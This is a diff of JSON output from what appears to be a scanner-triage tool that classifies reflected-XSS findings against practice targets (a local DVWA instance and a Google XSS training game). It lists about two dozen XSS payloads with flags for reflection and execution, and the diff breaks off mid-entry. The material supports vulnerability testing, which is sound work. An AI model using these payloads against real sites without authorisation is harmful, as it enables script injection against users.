@@ -5,450 +5,6 @@
         "confidence": "2",
         "cweid": "79",
         "classification": {
-            "label": "Likely False Positive",
-            "score": 0,
-            "triggered_rules": []
-        },
-        "features": {
-            "execution_confirmed": false,
-            "execution_count": 0,
-            "execution_ratio": 0.0,
-            "num_payloads_reflected": 0,
-            "reflection_ratio": 0.0,
-            "num_unescaped_reflections": 0,
-            "num_escaped_reflections": 0,
-            "original_zap_payload_reflected": false,
-            "context_diversity": 0,
-            "script_context": false,
-            "event_handler_context": false,
-            "attribute_context": false,
-            "text_context": false,
-            "escaped_payloads": 0,
-            "advanced_payloads_reflected": 0,
-            "risk": "High",
-            "confidence": "2",
-            "cwe": "79",
-            "method": "GET",
-            "parameter": "username",
-            "total_payloads": 23,
-            "likely_exploitable_count": 0,
-            "likely_exploitable_ratio": 0.0
-        },
-        "instances": [
-            {
-                "url": "http://127.0.0.1:4280/vulnerabilities/brute/?username=%27%22%3CscrIpt%3Ealert%281%29%3B%3C%2FscRipt%3E&password=zaptest&Login=zaptest",
-                "parameter": "username",
-                "payload": "</pre><scrIpt>alert(1);</scRipt><pre>",
-                "reflection_detected": false,
-                "executed": false,
-                "confirmed_xss": false
-            },
-            {
-                "url": "http://127.0.0.1:4280/vulnerabilities/brute/?username=%27%22%3CscrIpt%3Ealert%281%29%3B%3C%2FscRipt%3E&password=zaptest&Login=zaptest",
-                "parameter": "username",
-                "payload": "<scrIpt>alert(1);</scRipt>",
-                "reflection_detected": false,
-                "executed": false,
-                "confirmed_xss": false
-            },
-            {
-                "url": "http://127.0.0.1:4280/vulnerabilities/brute/?username=%27%22%3CscrIpt%3Ealert%281%29%3B%3C%2FscRipt%3E&password=zaptest&Login=zaptest",
-                "parameter": "username",
-                "payload": "\"><scrIpt>alert(1);</scRipt>",
-                "reflection_detected": false,
-                "executed": false,
-                "confirmed_xss": false
-            },
-            {
-                "url": "http://127.0.0.1:4280/vulnerabilities/brute/?username=%27%22%3CscrIpt%3Ealert%281%29%3B%3C%2FscRipt%3E&password=zaptest&Login=zaptest",
-                "parameter": "username",
-                "payload": "'><scrIpt>alert(1);</scRipt>",
-                "reflection_detected": false,
-                "executed": false,
-                "confirmed_xss": false
-            },
-            {
-                "url": "http://127.0.0.1:4280/vulnerabilities/brute/?username=%27%22%3CscrIpt%3Ealert%281%29%3B%3C%2FscRipt%3E&password=zaptest&Login=zaptest",
-                "parameter": "username",
-                "payload": "<img src=x onerror=alert(1)>",
-                "reflection_detected": false,
-                "executed": false,
-                "confirmed_xss": false
-            },
-            {
-                "url": "http://127.0.0.1:4280/vulnerabilities/brute/?username=%27%22%3CscrIpt%3Ealert%281%29%3B%3C%2FscRipt%3E&password=zaptest&Login=zaptest",
-                "parameter": "username",
-                "payload": "\"><img src=x onerror=alert(1)>",
-                "reflection_detected": false,
-                "executed": false,
-                "confirmed_xss": false
-            },
-            {
-                "url": "http://127.0.0.1:4280/vulnerabilities/brute/?username=%27%22%3CscrIpt%3Ealert%281%29%3B%3C%2FscRipt%3E&password=zaptest&Login=zaptest",
-                "parameter": "username",
-                "payload": "<svg onload=alert(1)>",
-                "reflection_detected": false,
-                "executed": false,
-                "confirmed_xss": false
-            },
-            {
-                "url": "http://127.0.0.1:4280/vulnerabilities/brute/?username=%27%22%3CscrIpt%3Ealert%281%29%3B%3C%2FscRipt%3E&password=zaptest&Login=zaptest",
-                "parameter": "username",
-                "payload": "\"><svg onload=alert(1)>",
-                "reflection_detected": false,
-                "executed": false,
-                "confirmed_xss": false
-            },
-            {
-                "url": "http://127.0.0.1:4280/vulnerabilities/brute/?username=%27%22%3CscrIpt%3Ealert%281%29%3B%3C%2FscRipt%3E&password=zaptest&Login=zaptest",
-                "parameter": "username",
-                "payload": "';alert(1);'",
-                "reflection_detected": false,
-                "executed": false,
-                "confirmed_xss": false
-            },
-            {
-                "url": "http://127.0.0.1:4280/vulnerabilities/brute/?username=%27%22%3CscrIpt%3Ealert%281%29%3B%3C%2FscRipt%3E&password=zaptest&Login=zaptest",
-                "parameter": "username",
-                "payload": "\";alert(1);\"",
-                "reflection_detected": false,
-                "executed": false,
-                "confirmed_xss": false
-            },
-            {
-                "url": "http://127.0.0.1:4280/vulnerabilities/brute/?username=%27%22%3CscrIpt%3Ealert%281%29%3B%3C%2FscRipt%3E&password=zaptest&Login=zaptest",
-                "parameter": "username",
-                "payload": ";alert(1)",
-                "reflection_detected": false,
-                "executed": false,
-                "confirmed_xss": false
-            },
-            {
-                "url": "http://127.0.0.1:4280/vulnerabilities/brute/?username=%27%22%3CscrIpt%3Ealert%281%29%3B%3C%2FscRipt%3E&password=zaptest&Login=zaptest",
-                "parameter": "username",
-                "payload": "'-alert(1)-'",
-                "reflection_detected": false,
-                "executed": false,
-                "confirmed_xss": false
-            },
-            {
-                "url": "http://127.0.0.1:4280/vulnerabilities/brute/?username=%27%22%3CscrIpt%3Ealert%281%29%3B%3C%2FscRipt%3E&password=zaptest&Login=zaptest",
-                "parameter": "username",
-                "payload": "<button onclick=alert(1)>",
-                "reflection_detected": false,
-                "executed": false,
-                "confirmed_xss": false
-            },
-            {
-                "url": "http://127.0.0.1:4280/vulnerabilities/brute/?username=%27%22%3CscrIpt%3Ealert%281%29%3B%3C%2FscRipt%3E&password=zaptest&Login=zaptest",
-                "parameter": "username",
-                "payload": "<body onload=alert(1)>",
-                "reflection_detected": false,
-                "executed": false,
-                "confirmed_xss": false
-            },
-            {
-                "url": "http://127.0.0.1:4280/vulnerabilities/brute/?username=%27%22%3CscrIpt%3Ealert%281%29%3B%3C%2FscRipt%3E&password=zaptest&Login=zaptest",
-                "parameter": "username",
-                "payload": "<iframe src=\"javascript:alert(1)\">",
-                "reflection_detected": false,
-                "executed": false,
-                "confirmed_xss": false
-            },
-            {
-                "url": "http://127.0.0.1:4280/vulnerabilities/brute/?username=%27%22%3CscrIpt%3Ealert%281%29%3B%3C%2FscRipt%3E&password=zaptest&Login=zaptest",
-                "parameter": "username",
-                "payload": "<input onfocus=alert(1) autofocus>",
-                "reflection_detected": false,
-                "executed": false,
-                "confirmed_xss": false
-            },
-            {
-                "url": "http://127.0.0.1:4280/vulnerabilities/brute/?username=%27%22%3CscrIpt%3Ealert%281%29%3B%3C%2FscRipt%3E&password=zaptest&Login=zaptest",
-                "parameter": "username",
-                "payload": "<details open ontoggle=alert(1)>",
-                "reflection_detected": false,
-                "executed": false,
-                "confirmed_xss": false
-            },
-            {
-                "url": "http://127.0.0.1:4280/vulnerabilities/brute/?username=%27%22%3CscrIpt%3Ealert%281%29%3B%3C%2FscRipt%3E&password=zaptest&Login=zaptest",
-                "parameter": "username",
-                "payload": "<marquee onstart=alert(1)>",
-                "reflection_detected": false,
-                "executed": false,
-                "confirmed_xss": false
-            },
-            {
-                "url": "http://127.0.0.1:4280/vulnerabilities/brute/?username=%27%22%3CscrIpt%3Ealert%281%29%3B%3C%2FscRipt%3E&password=zaptest&Login=zaptest",
-                "parameter": "username",
-                "payload": "<math><mtext><table><mglyph src=x onerror=alert(1)>",
-                "reflection_detected": false,
-                "executed": false,
-                "confirmed_xss": false
-            },
-            {
-                "url": "http://127.0.0.1:4280/vulnerabilities/brute/?username=%27%22%3CscrIpt%3Ealert%281%29%3B%3C%2FscRipt%3E&password=zaptest&Login=zaptest",
-                "parameter": "username",
-                "payload": "javascript:alert(1)",
-                "reflection_detected": false,
-                "executed": false,
-                "confirmed_xss": false
-            },
-            {
-                "url": "http://127.0.0.1:4280/vulnerabilities/brute/?username=%27%22%3CscrIpt%3Ealert%281%29%3B%3C%2FscRipt%3E&password=zaptest&Login=zaptest",
-                "parameter": "username",
-                "payload": "<a href=\"javascript:alert(1)\">click</a>",
-                "reflection_detected": false,
-                "executed": false,
-                "confirmed_xss": false
-            },
-            {
-                "url": "http://127.0.0.1:4280/vulnerabilities/brute/?username=%27%22%3CscrIpt%3Ealert%281%29%3B%3C%2FscRipt%3E&password=zaptest&Login=zaptest",
-                "parameter": "username",
-                "payload": "</title><scrIpt>alert(1);</scRipt>",
-                "reflection_detected": false,
-                "executed": false,
-                "confirmed_xss": false
-            },
-            {
-                "url": "http://127.0.0.1:4280/vulnerabilities/brute/?username=%27%22%3CscrIpt%3Ealert%281%29%3B%3C%2FscRipt%3E&password=zaptest&Login=zaptest",
-                "parameter": "username",
-                "payload": "</textarea><scrIpt>alert(1);</scRipt>",
-                "reflection_detected": false,
-                "executed": false,
-                "confirmed_xss": false
-            }
-        ]
-    },
-    {
-        "name": "Cross Site Scripting (Reflected)",
-        "risk": "High",
-        "confidence": "2",
-        "cweid": "79",
-        "classification": {
-            "label": "Likely False Positive",
-            "score": 0,
-            "triggered_rules": []
-        },
-        "features": {
-            "execution_confirmed": false,
-            "execution_count": 0,
-            "execution_ratio": 0.0,
-            "num_payloads_reflected": 0,
-            "reflection_ratio": 0.0,
-            "num_unescaped_reflections": 0,
-            "num_escaped_reflections": 0,
-            "original_zap_payload_reflected": false,
-            "context_diversity": 0,
-            "script_context": false,
-            "event_handler_context": false,
-            "attribute_context": false,
-            "text_context": false,
-            "escaped_payloads": 0,
-            "advanced_payloads_reflected": 0,
-            "risk": "High",
-            "confidence": "2",
-            "cwe": "79",
-            "method": "GET",
-            "parameter": "id",
-            "total_payloads": 23,
-            "likely_exploitable_count": 0,
-            "likely_exploitable_ratio": 0.0
-        },
-        "instances": [
-            {
-                "url": "http://127.0.0.1:4280/vulnerabilities/sqli/?id=%27%22%3CscrIpt%3Ealert%281%29%3B%3C%2FscRipt%3E&Submit=zaptest",
-                "parameter": "id",
-                "payload": "</pre><scrIpt>alert(1);</scRipt><pre>",
-                "reflection_detected": false,
-                "executed": false,
-                "confirmed_xss": false
-            },
-            {
-                "url": "http://127.0.0.1:4280/vulnerabilities/sqli/?id=%27%22%3CscrIpt%3Ealert%281%29%3B%3C%2FscRipt%3E&Submit=zaptest",
-                "parameter": "id",
-                "payload": "<scrIpt>alert(1);</scRipt>",
-                "reflection_detected": false,
-                "executed": false,
-                "confirmed_xss": false
-            },
-            {
-                "url": "http://127.0.0.1:4280/vulnerabilities/sqli/?id=%27%22%3CscrIpt%3Ealert%281%29%3B%3C%2FscRipt%3E&Submit=zaptest",
-                "parameter": "id",
-                "payload": "\"><scrIpt>alert(1);</scRipt>",
-                "reflection_detected": false,
-                "executed": false,
-                "confirmed_xss": false
-            },
-            {
-                "url": "http://127.0.0.1:4280/vulnerabilities/sqli/?id=%27%22%3CscrIpt%3Ealert%281%29%3B%3C%2FscRipt%3E&Submit=zaptest",
-                "parameter": "id",
-                "payload": "'><scrIpt>alert(1);</scRipt>",
-                "reflection_detected": false,
-                "executed": false,
-                "confirmed_xss": false
-            },
-            {
-                "url": "http://127.0.0.1:4280/vulnerabilities/sqli/?id=%27%22%3CscrIpt%3Ealert%281%29%3B%3C%2FscRipt%3E&Submit=zaptest",
-                "parameter": "id",
-                "payload": "<img src=x onerror=alert(1)>",
-                "reflection_detected": false,
-                "executed": false,
-                "confirmed_xss": false
-            },
-            {
-                "url": "http://127.0.0.1:4280/vulnerabilities/sqli/?id=%27%22%3CscrIpt%3Ealert%281%29%3B%3C%2FscRipt%3E&Submit=zaptest",
-                "parameter": "id",
-                "payload": "\"><img src=x onerror=alert(1)>",
-                "reflection_detected": false,
-                "executed": false,
-                "confirmed_xss": false
-            },
-            {
-                "url": "http://127.0.0.1:4280/vulnerabilities/sqli/?id=%27%22%3CscrIpt%3Ealert%281%29%3B%3C%2FscRipt%3E&Submit=zaptest",
-                "parameter": "id",
-                "payload": "<svg onload=alert(1)>",
-                "reflection_detected": false,
-                "executed": false,
-                "confirmed_xss": false
-            },
-            {
-                "url": "http://127.0.0.1:4280/vulnerabilities/sqli/?id=%27%22%3CscrIpt%3Ealert%281%29%3B%3C%2FscRipt%3E&Submit=zaptest",
-                "parameter": "id",
-                "payload": "\"><svg onload=alert(1)>",
-                "reflection_detected": false,
-                "executed": false,
-                "confirmed_xss": false
-            },
-            {
-                "url": "http://127.0.0.1:4280/vulnerabilities/sqli/?id=%27%22%3CscrIpt%3Ealert%281%29%3B%3C%2FscRipt%3E&Submit=zaptest",
-                "parameter": "id",
-                "payload": "';alert(1);'",
-                "reflection_detected": false,
-                "executed": false,
-                "confirmed_xss": false
-            },
-            {
-                "url": "http://127.0.0.1:4280/vulnerabilities/sqli/?id=%27%22%3CscrIpt%3Ealert%281%29%3B%3C%2FscRipt%3E&Submit=zaptest",
-                "parameter": "id",
-                "payload": "\";alert(1);\"",
-                "reflection_detected": false,
-                "executed": false,
-                "confirmed_xss": false
-            },
-            {
-                "url": "http://127.0.0.1:4280/vulnerabilities/sqli/?id=%27%22%3CscrIpt%3Ealert%281%29%3B%3C%2FscRipt%3E&Submit=zaptest",
-                "parameter": "id",
-                "payload": ";alert(1)",
-                "reflection_detected": false,
-                "executed": false,
-                "confirmed_xss": false
-            },
-            {
-                "url": "http://127.0.0.1:4280/vulnerabilities/sqli/?id=%27%22%3CscrIpt%3Ealert%281%29%3B%3C%2FscRipt%3E&Submit=zaptest",
-                "parameter": "id",
-                "payload": "'-alert(1)-'",
-                "reflection_detected": false,
-                "executed": false,
-                "confirmed_xss": false
-            },
-            {
-                "url": "http://127.0.0.1:4280/vulnerabilities/sqli/?id=%27%22%3CscrIpt%3Ealert%281%29%3B%3C%2FscRipt%3E&Submit=zaptest",
-                "parameter": "id",
-                "payload": "<button onclick=alert(1)>",
-                "reflection_detected": false,
-                "executed": false,
-                "confirmed_xss": false
-            },
-            {
-                "url": "http://127.0.0.1:4280/vulnerabilities/sqli/?id=%27%22%3CscrIpt%3Ealert%281%29%3B%3C%2FscRipt%3E&Submit=zaptest",
-                "parameter": "id",
-                "payload": "<body onload=alert(1)>",
-                "reflection_detected": false,
-                "executed": false,
-                "confirmed_xss": false
-            },
-            {
-                "url": "http://127.0.0.1:4280/vulnerabilities/sqli/?id=%27%22%3CscrIpt%3Ealert%281%29%3B%3C%2FscRipt%3E&Submit=zaptest",
-                "parameter": "id",
-                "payload": "<iframe src=\"javascript:alert(1)\">",
-                "reflection_detected": false,
-                "executed": false,
-                "confirmed_xss": false
-            },
-            {
-                "url": "http://127.0.0.1:4280/vulnerabilities/sqli/?id=%27%22%3CscrIpt%3Ealert%281%29%3B%3C%2FscRipt%3E&Submit=zaptest",
-                "parameter": "id",
-                "payload": "<input onfocus=alert(1) autofocus>",
-                "reflection_detected": false,
-                "executed": false,
-                "confirmed_xss": false
-            },
-            {
-                "url": "http://127.0.0.1:4280/vulnerabilities/sqli/?id=%27%22%3CscrIpt%3Ealert%281%29%3B%3C%2FscRipt%3E&Submit=zaptest",
-                "parameter": "id",
-                "payload": "<details open ontoggle=alert(1)>",
-                "reflection_detected": false,
-                "executed": false,
-                "confirmed_xss": false
-            },
-            {
-                "url": "http://127.0.0.1:4280/vulnerabilities/sqli/?id=%27%22%3CscrIpt%3Ealert%281%29%3B%3C%2FscRipt%3E&Submit=zaptest",
-                "parameter": "id",
-                "payload": "<marquee onstart=alert(1)>",
-                "reflection_detected": false,
-                "executed": false,
-                "confirmed_xss": false
-            },
-            {
-                "url": "http://127.0.0.1:4280/vulnerabilities/sqli/?id=%27%22%3CscrIpt%3Ealert%281%29%3B%3C%2FscRipt%3E&Submit=zaptest",
-                "parameter": "id",
-                "payload": "<math><mtext><table><mglyph src=x onerror=alert(1)>",
-                "reflection_detected": false,
-                "executed": false,
-                "confirmed_xss": false
-            },
-            {
-                "url": "http://127.0.0.1:4280/vulnerabilities/sqli/?id=%27%22%3CscrIpt%3Ealert%281%29%3B%3C%2FscRipt%3E&Submit=zaptest",
-                "parameter": "id",
-                "payload": "javascript:alert(1)",
-                "reflection_detected": false,
-                "executed": false,
-                "confirmed_xss": false
-            },
-            {
-                "url": "http://127.0.0.1:4280/vulnerabilities/sqli/?id=%27%22%3CscrIpt%3Ealert%281%29%3B%3C%2FscRipt%3E&Submit=zaptest",
-                "parameter": "id",
-                "payload": "<a href=\"javascript:alert(1)\">click</a>",
-                "reflection_detected": false,
-                "executed": false,
-                "confirmed_xss": false
-            },
-            {
-                "url": "http://127.0.0.1:4280/vulnerabilities/sqli/?id=%27%22%3CscrIpt%3Ealert%281%29%3B%3C%2FscRipt%3E&Submit=zaptest",
-                "parameter": "id",
-                "payload": "</title><scrIpt>alert(1);</scRipt>",
-                "reflection_detected": false,
-                "executed": false,
-                "confirmed_xss": false
-            },
-            {
-                "url": "http://127.0.0.1:4280/vulnerabilities/sqli/?id=%27%22%3CscrIpt%3Ealert%281%29%3B%3C%2FscRipt%3E&Submit=zaptest",
-                "parameter": "id",
-                "payload": "</textarea><scrIpt>alert(1);</scRipt>",
-                "reflection_detected": false,
-                "executed": false,
-                "confirmed_xss": false
-            }
-        ]
-    },
-    {
-        "name": "Cross Site Scripting (Reflected)",
-        "risk": "High",
-        "confidence": "2",
-        "cweid": "79",
-        "classification": {
             "label": "True Positive",
             "score": 100,
             "triggered_rules": [
@@ -479,866 +35,195 @@
             "confidence": "2",
             "cwe": "79",
             "method": "GET",
-            "parameter": "name",
+            "parameter": "query",
             "total_payloads": 23,
             "likely_exploitable_count": 23,
             "likely_exploitable_ratio": 1.0
         },
         "instances": [
             {
-                "url": "http://127.0.0.1:4280/vulnerabilities/xss_r/?name=%3C%2Fpre%3E%3CscrIpt%3Ealert%281%29%3B%3C%2FscRipt%3E%3Cpre%3E",
-                "parameter": "name",
+                "url": "https://xss-game.appspot.com/level1/frame?query=%3C%2Fb%3E%3CscrIpt%3Ealert%281%29%3B%3C%2FscRipt%3E%3Cb%3E",
+                "parameter": "query",
                 "payload": "</pre><scrIpt>alert(1);</scRipt><pre>",
                 "reflection_detected": true,
                 "executed": true,
                 "confirmed_xss": true
             },
             {
-                "url": "http://127.0.0.1:4280/vulnerabilities/xss_r/?name=%3C%2Fpre%3E%3CscrIpt%3Ealert%281%29%3B%3C%2FscRipt%3E%3Cpre%3E",
-                "parameter": "name",
+                "url": "https://xss-game.appspot.com/level1/frame?query=%3C%2Fb%3E%3CscrIpt%3Ealert%281%29%3B%3C%2FscRipt%3E%3Cb%3E",
+                "parameter": "query",
                 "payload": "<scrIpt>alert(1);</scRipt>",
                 "reflection_detected": true,
                 "executed": true,
                 "confirmed_xss": true
             },
             {
-                "url": "http://127.0.0.1:4280/vulnerabilities/xss_r/?name=%3C%2Fpre%3E%3CscrIpt%3Ealert%281%29%3B%3C%2FscRipt%3E%3Cpre%3E",
-                "parameter": "name",
+                "url": "https://xss-game.appspot.com/level1/frame?query=%3C%2Fb%3E%3CscrIpt%3Ealert%281%29%3B%3C%2FscRipt%3E%3Cb%3E",
+                "parameter": "query",
                 "payload": "\"><scrIpt>alert(1);</scRipt>",
                 "reflection_detected": true,
                 "executed": true,
                 "confirmed_xss": true
             },
             {
-                "url": "http://127.0.0.1:4280/vulnerabilities/xss_r/?name=%3C%2Fpre%3E%3CscrIpt%3Ealert%281%29%3B%3C%2FscRipt%3E%3Cpre%3E",
-                "parameter": "name",
+                "url": "https://xss-game.appspot.com/level1/frame?query=%3C%2Fb%3E%3CscrIpt%3Ealert%281%29%3B%3C%2FscRipt%3E%3Cb%3E",
+                "parameter": "query",
                 "payload": "'><scrIpt>alert(1);</scRipt>",
                 "reflection_detected": true,
                 "executed": true,
                 "confirmed_xss": true
             },
             {
-                "url": "http://127.0.0.1:4280/vulnerabilities/xss_r/?name=%3C%2Fpre%3E%3CscrIpt%3Ealert%281%29%3B%3C%2FscRipt%3E%3Cpre%3E",
-                "parameter": "name",
+                "url": "https://xss-game.appspot.com/level1/frame?query=%3C%2Fb%3E%3CscrIpt%3Ealert%281%29%3B%3C%2FscRipt%3E%3Cb%3E",
+                "parameter": "query",
                 "payload": "<img src=x onerror=alert(1)>",
                 "reflection_detected": true,
                 "executed": true,
                 "confirmed_xss": true
             },
             {
-                "url": "http://127.0.0.1:4280/vulnerabilities/xss_r/?name=%3C%2Fpre%3E%3CscrIpt%3Ealert%281%29%3B%3C%2FscRipt%3E%3Cpre%3E",
-                "parameter": "name",
+                "url": "https://xss-game.appspot.com/level1/frame?query=%3C%2Fb%3E%3CscrIpt%3Ealert%281%29%3B%3C%2FscRipt%3E%3Cb%3E",
+                "parameter": "query",
                 "payload": "\"><img src=x onerror=alert(1)>",
                 "reflection_detected": true,
                 "executed": true,
                 "confirmed_xss": true
             },
             {
-                "url": "http://127.0.0.1:4280/vulnerabilities/xss_r/?name=%3C%2Fpre%3E%3CscrIpt%3Ealert%281%29%3B%3C%2FscRipt%3E%3Cpre%3E",
-                "parameter": "name",
+                "url": "https://xss-game.appspot.com/level1/frame?query=%3C%2Fb%3E%3CscrIpt%3Ealert%281%29%3B%3C%2FscRipt%3E%3Cb%3E",
+                "parameter": "query",
                 "payload": "<svg onload=alert(1)>",
                 "reflection_detected": true,
                 "executed": true,
                 "confirmed_xss": true
             },
             {
-                "url": "http://127.0.0.1:4280/vulnerabilities/xss_r/?name=%3C%2Fpre%3E%3CscrIpt%3Ealert%281%29%3B%3C%2FscRipt%3E%3Cpre%3E",
-                "parameter": "name",
+                "url": "https://xss-game.appspot.com/level1/frame?query=%3C%2Fb%3E%3CscrIpt%3Ealert%281%29%3B%3C%2FscRipt%3E%3Cb%3E",
+                "parameter": "query",
                 "payload": "\"><svg onload=alert(1)>",
                 "reflection_detected": true,
                 "executed": true,
                 "confirmed_xss": true
             },
             {
-                "url": "http://127.0.0.1:4280/vulnerabilities/xss_r/?name=%3C%2Fpre%3E%3CscrIpt%3Ealert%281%29%3B%3C%2FscRipt%3E%3Cpre%3E",
-                "parameter": "name",
+                "url": "https://xss-game.appspot.com/level1/frame?query=%3C%2Fb%3E%3CscrIpt%3Ealert%281%29%3B%3C%2FscRipt%3E%3Cb%3E",
+                "parameter": "query",
                 "payload": "';alert(1);'",
                 "reflection_detected": true,
                 "executed": false,
                 "confirmed_xss": false
             },
             {
-                "url": "http://127.0.0.1:4280/vulnerabilities/xss_r/?name=%3C%2Fpre%3E%3CscrIpt%3Ealert%281%29%3B%3C%2FscRipt%3E%3Cpre%3E",
-                "parameter": "name",
+                "url": "https://xss-game.appspot.com/level1/frame?query=%3C%2Fb%3E%3CscrIpt%3Ealert%281%29%3B%3C%2FscRipt%3E%3Cb%3E",
+                "parameter": "query",
                 "payload": "\";alert(1);\"",
                 "reflection_detected": true,
                 "executed": false,
                 "confirmed_xss": false
             },
             {
-                "url": "http://127.0.0.1:4280/vulnerabilities/xss_r/?name=%3C%2Fpre%3E%3CscrIpt%3Ealert%281%29%3B%3C%2FscRipt%3E%3Cpre%3E",
-                "parameter": "name",
+                "url": "https://xss-game.appspot.com/level1/frame?query=%3C%2Fb%3E%3CscrIpt%3Ealert%281%29%3B%3C%2FscRipt%3E%3Cb%3E",
+                "parameter": "query",
                 "payload": ";alert(1)",
                 "reflection_detected": true,
                 "executed": false,
                 "confirmed_xss": false
             },
             {
-                "url": "http://127.0.0.1:4280/vulnerabilities/xss_r/?name=%3C%2Fpre%3E%3CscrIpt%3Ealert%281%29%3B%3C%2FscRipt%3E%3Cpre%3E",
-                "parameter": "name",
+                "url": "https://xss-game.appspot.com/level1/frame?query=%3C%2Fb%3E%3CscrIpt%3Ealert%281%29%3B%3C%2FscRipt%3E%3Cb%3E",
+                "parameter": "query",
                 "payload": "'-alert(1)-'",
                 "reflection_detected": true,
                 "executed": false,
                 "confirmed_xss": false
             },
             {
-                "url": "http://127.0.0.1:4280/vulnerabilities/xss_r/?name=%3C%2Fpre%3E%3CscrIpt%3Ealert%281%29%3B%3C%2FscRipt%3E%3Cpre%3E",
-                "parameter": "name",
+                "url": "https://xss-game.appspot.com/level1/frame?query=%3C%2Fb%3E%3CscrIpt%3Ealert%281%29%3B%3C%2FscRipt%3E%3Cb%3E",
+                "parameter": "query",
                 "payload": "<button onclick=alert(1)>",
                 "reflection_detected": true,
                 "executed": false,
                 "confirmed_xss": false
             },
             {
-                "url": "http://127.0.0.1:4280/vulnerabilities/xss_r/?name=%3C%2Fpre%3E%3CscrIpt%3Ealert%281%29%3B%3C%2FscRipt%3E%3Cpre%3E",
-                "parameter": "name",
+                "url": "https://xss-game.appspot.com/level1/frame?query=%3C%2Fb%3E%3CscrIpt%3Ealert%281%29%3B%3C%2FscRipt%3E%3Cb%3E",
+                "parameter": "query",
                 "payload": "<body onload=alert(1)>",
                 "reflection_detected": true,
                 "executed": true,
                 "confirmed_xss": true
             },
             {
-                "url": "http://127.0.0.1:4280/vulnerabilities/xss_r/?name=%3C%2Fpre%3E%3CscrIpt%3Ealert%281%29%3B%3C%2FscRipt%3E%3Cpre%3E",
-                "parameter": "name",
+                "url": "https://xss-game.appspot.com/level1/frame?query=%3C%2Fb%3E%3CscrIpt%3Ealert%281%29%3B%3C%2FscRipt%3E%3Cb%3E",
+                "parameter": "query",
                 "payload": "<iframe src=\"javascript:alert(1)\">",
                 "reflection_detected": true,
                 "executed": true,
                 "confirmed_xss": true
             },
             {
-                "url": "http://127.0.0.1:4280/vulnerabilities/xss_r/?name=%3C%2Fpre%3E%3CscrIpt%3Ealert%281%29%3B%3C%2FscRipt%3E%3Cpre%3E",
-                "parameter": "name",
+                "url": "https://xss-game.appspot.com/level1/frame?query=%3C%2Fb%3E%3CscrIpt%3Ealert%281%29%3B%3C%2FscRipt%3E%3Cb%3E",
+                "parameter": "query",
                 "payload": "<input onfocus=alert(1) autofocus>",
                 "reflection_detected": true,
                 "executed": true,
                 "confirmed_xss": true
             },
             {
-                "url": "http://127.0.0.1:4280/vulnerabilities/xss_r/?name=%3C%2Fpre%3E%3CscrIpt%3Ealert%281%29%3B%3C%2FscRipt%3E%3Cpre%3E",
-                "parameter": "name",
+                "url": "https://xss-game.appspot.com/level1/frame?query=%3C%2Fb%3E%3CscrIpt%3Ealert%281%29%3B%3C%2FscRipt%3E%3Cb%3E",
+                "parameter": "query",
                 "payload": "<details open ontoggle=alert(1)>",
                 "reflection_detected": true,
                 "executed": true,
                 "confirmed_xss": true
             },
             {
-                "url": "http://127.0.0.1:4280/vulnerabilities/xss_r/?name=%3C%2Fpre%3E%3CscrIpt%3Ealert%281%29%3B%3C%2FscRipt%3E%3Cpre%3E",
-                "parameter": "name",
+                "url": "https://xss-game.appspot.com/level1/frame?query=%3C%2Fb%3E%3CscrIpt%3Ealert%281%29%3B%3C%2FscRipt%3E%3Cb%3E",
+                "parameter": "query",
                 "payload": "<marquee onstart=alert(1)>",
                 "reflection_detected": true,
                 "executed": false,
                 "confirmed_xss": false
             },
             {
-                "url": "http://127.0.0.1:4280/vulnerabilities/xss_r/?name=%3C%2Fpre%3E%3CscrIpt%3Ealert%281%29%3B%3C%2FscRipt%3E%3Cpre%3E",
-                "parameter": "name",
+                "url": "https://xss-game.appspot.com/level1/frame?query=%3C%2Fb%3E%3CscrIpt%3Ealert%281%29%3B%3C%2FscRipt%3E%3Cb%3E",
+                "parameter": "query",
                 "payload": "<math><mtext><table><mglyph src=x onerror=alert(1)>",
                 "reflection_detected": true,
                 "executed": false,
                 "confirmed_xss": false
             },
             {
-                "url": "http://127.0.0.1:4280/vulnerabilities/xss_r/?name=%3C%2Fpre%3E%3CscrIpt%3Ealert%281%29%3B%3C%2FscRipt%3E%3Cpre%3E",
-                "parameter": "name",
+                "url": "https://xss-game.appspot.com/level1/frame?query=%3C%2Fb%3E%3CscrIpt%3Ealert%281%29%3B%3C%2FscRipt%3E%3Cb%3E",
+                "parameter": "query",
                 "payload": "javascript:alert(1)",
                 "reflection_detected": true,
                 "executed": false,
                 "confirmed_xss": false
             },
             {
-                "url": "http://127.0.0.1:4280/vulnerabilities/xss_r/?name=%3C%2Fpre%3E%3CscrIpt%3Ealert%281%29%3B%3C%2FscRipt%3E%3Cpre%3E",
-                "parameter": "name",
+                "url": "https://xss-game.appspot.com/level1/frame?query=%3C%2Fb%3E%3CscrIpt%3Ealert%281%29%3B%3C%2FscRipt%3E%3Cb%3E",
+                "parameter": "query",
                 "payload": "<a href=\"javascript:alert(1)\">click</a>",
                 "reflection_detected": true,
                 "executed": false,
                 "confirmed_xss": false
             },
             {
-                "url": "http://127.0.0.1:4280/vulnerabilities/xss_r/?name=%3C%2Fpre%3E%3CscrIpt%3Ealert%281%29%3B%3C%2FscRipt%3E%3Cpre%3E",
-                "parameter": "name",
+                "url": "https://xss-game.appspot.com/level1/frame?query=%3C%2Fb%3E%3CscrIpt%3Ealert%281%29%3B%3C%2FscRipt%3E%3Cb%3E",
+                "parameter": "query",
                 "payload": "</title><scrIpt>alert(1);</scRipt>",
                 "reflection_detected": true,
                 "executed": true,
                 "confirmed_xss": true
             },
             {
-                "url": "http://127.0.0.1:4280/vulnerabilities/xss_r/?name=%3C%2Fpre%3E%3CscrIpt%3Ealert%281%29%3B%3C%2FscRipt%3E%3Cpre%3E",
-                "parameter": "name",
+                "url": "https://xss-game.appspot.com/level1/frame?query=%3C%2Fb%3E%3CscrIpt%3Ealert%281%29%3B%3C%2FscRipt%3E%3Cb%3E",
+                "parameter": "query",
                 "payload": "</textarea><scrIpt>alert(1);</scRipt>",
                 "reflection_detected": true,
                 "executed": true,
                 "confirmed_xss": true
-            }
-        ]
-    },
-    {
-        "name": "Cross Site Scripting (Reflected)",
-        "risk": "High",
-        "confidence": "2",
-        "cweid": "79",
-        "classification": {
-            "label": "Needs Review",
-            "score": 68,
-            "triggered_rules": [
-                "Script context detected (+15)",
-                "Reflection ratio > 80% (+10)",
-                "Advanced payloads reflected >= 5 (+8)",
-                "Unescaped payload reflection detected (+35)"
-            ]
-        },
-        "features": {
-            "execution_confirmed": false,
-            "execution_count": 0,
-            "execution_ratio": 0.0,
-            "num_payloads_reflected": 23,
-            "reflection_ratio": 1.0,
-            "num_unescaped_reflections": 23,
-            "num_escaped_reflections": 0,
